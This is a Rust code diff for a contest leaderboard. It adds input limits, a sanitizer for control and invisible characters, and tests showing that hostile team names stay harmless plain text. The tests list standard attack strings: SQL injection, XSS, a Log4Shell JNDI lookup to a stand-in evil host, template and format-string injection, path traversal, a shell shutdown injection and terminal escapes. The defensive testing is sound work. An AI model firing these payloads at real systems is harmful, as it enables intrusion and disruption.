@@ -104,6 +104,42 @@ pub struct Entry {
     pub score: f64,
 }
 
+/// Limits on text that arrives from outside (web UI, API feeds): teams pick their own
+/// names, and some will pick hostile ones.
+pub const NAME_MAX: usize = 40;
+pub const TEXT_MAX: usize = 300;
+pub const UNIT_MAX: usize = 12;
+pub const ENTRIES_MAX: usize = 500;
+
+/// Characters that are invisible or change how surrounding text displays: zero-width
+/// spaces and joiners, bidirectional overrides, the byte-order mark.
+fn invisible(c: char) -> bool {
+    matches!(c, '\u{200B}'..='\u{200F}' | '\u{202A}'..='\u{202E}' | '\u{2060}'..='\u{2064}' | '\u{2066}'..='\u{2069}' | '\u{FEFF}')
+}
+
+/// Drops control characters and invisible formatting characters; `newlines` keeps '\n'.
+pub fn strip_unsafe(s: &str, newlines: bool) -> String {
+    s.chars().filter(|&c| !(invisible(c) || (c.is_control() && !(newlines && c == '\n')))).collect()
+}
+
+/// Cleans user text: drops control characters (terminal escape sequences, NUL, ...) and
+/// invisible formatting characters (look-alike names, reversed text), trims, and refuses
+/// empty or over-long text. `newlines` keeps line breaks (multi-line text items).
+/// Everything else, including quotes, `<`, `;` and SQL, is kept as plain characters: it's
+/// only ever drawn, shown as text, or written by the JSON serializer.
+pub fn clean_text(s: &str, max: usize, newlines: bool, what: &str) -> Result<String> {
+    let kept = strip_unsafe(s, newlines);
+    let kept = kept.trim().to_string();
+    if kept.is_empty() {
+        bail!("{what} can't be empty");
+    }
+    let n = kept.chars().count();
+    if n > max {
+        bail!("{what} is {n} characters; the limit is {max}");
+    }
+    Ok(kept)
+}
+
 /// Highest score: points are shown with up to four digits.
 pub const MAX_SCORE: f64 = 9999.0;
 
@@ -299,11 +335,11 @@ impl Show {
                     id: "foxhunt".into(),
                     title: "FOX HUNT".into(),
                     ascending: false,
-                    unit: " POINTS".into(),
+                    unit: String::new(),
                     // Last year's winner, and a name too long to show still: it scrolls.
                     entries: [teams([3.0, 5.0, 2.0]), vec![Entry { name: "TEAM TRASH(L)PANDA".into(), score: 6.0 }]].concat(),
                 },
-                Board { id: "antenna".into(), title: "ANTENNA CONTEST".into(), ascending: false, unit: " POINTS".into(), entries: teams([12.0, 9.0, 15.0]) },
+                Board { id: "antenna".into(), title: "ANTENNA CONTEST".into(), ascending: false, unit: String::new(), entries: teams([12.0, 9.0, 15.0]) },
             ],
         }
     }
@@ -514,6 +550,49 @@ mod tests {
         let reopened = ShowStore::open(&dir).unwrap();
         assert_eq!(reopened.read().boards[0].entries.len(), 200, "all signups on disk");
         std::fs::remove_dir_all(dir).unwrap();
+    }
+
+    /// Names DEF CON teams will try. They must come through as harmless plain text.
+    #[test]
+    fn hostile_names_are_cleaned_or_refused() {
+        let ok = |s: &str| clean_text(s, NAME_MAX, false, "name").unwrap();
+        for literal in [
+            "Robert'); DROP TABLE teams;--",
+            "<script>alert(1)</script>",
+            "<img src=x onerror=alert(1)>",
+            "${jndi:ldap://evil.example/a}",
+            "{{7*7}}",
+            "%s%s%s%n",
+            "../../etc/passwd",
+            "'; shutdown -h now; '",
+            r#""}],"items":[],"x":""#,
+            "🦝 RACCOONS",
+        ] {
+            assert_eq!(ok(literal), literal, "kept as plain text");
+        }
+        assert_eq!(ok("\u{1b}[2J\u{1b}[31mPWNED"), "[2J[31mPWNED", "terminal escapes lose their ESC");
+        assert_eq!(ok("TEAM\u{202E}A"), "TEAMA", "no right-to-left override");
+        assert_eq!(ok("TEAM\u{200B} A"), "TEAM A", "no zero-width look-alikes");
+        assert_eq!(ok("\u{0}NULL\r\n"), "NULL");
+        assert_eq!(clean_text("TWO\nLINES", TEXT_MAX, true, "text").unwrap(), "TWO\nLINES");
+        assert!(clean_text("", NAME_MAX, false, "name").is_err());
+        assert!(clean_text(" \u{200B}\t ", NAME_MAX, false, "name").is_err());
+        assert!(clean_text(&"A".repeat(41), NAME_MAX, false, "name").is_err());
+        assert!(clean_text(&"A".repeat(40), NAME_MAX, false, "name").is_ok());
+    }
+
+    /// The same names survive the trip through show.json and the leaderboard unchanged.
+    #[test]
+    fn hostile_names_round_trip_through_show_json() {
+        let mut b = Board { id: "b".into(), title: "B".into(), ascending: false, unit: String::new(), entries: vec![] };
+        let names = ["ROBERT'); DROP TABLE TEAMS;--", "<SCRIPT>ALERT(1)</SCRIPT>", r#""}],"ITEMS":[],"X":""#, "\\"];
+        for n in names {
+            b.upsert(Entry { name: n.into(), score: 0.0 });
+        }
+        let show = Show { boards: vec![b], ..Default::default() };
+        let back: Show = serde_json::from_str(&serde_json::to_string_pretty(&show).unwrap()).unwrap();
+        assert_eq!(back, show);
+        assert_eq!(back.boards[0].ranked().len(), 4);
     }
 
     #[test]
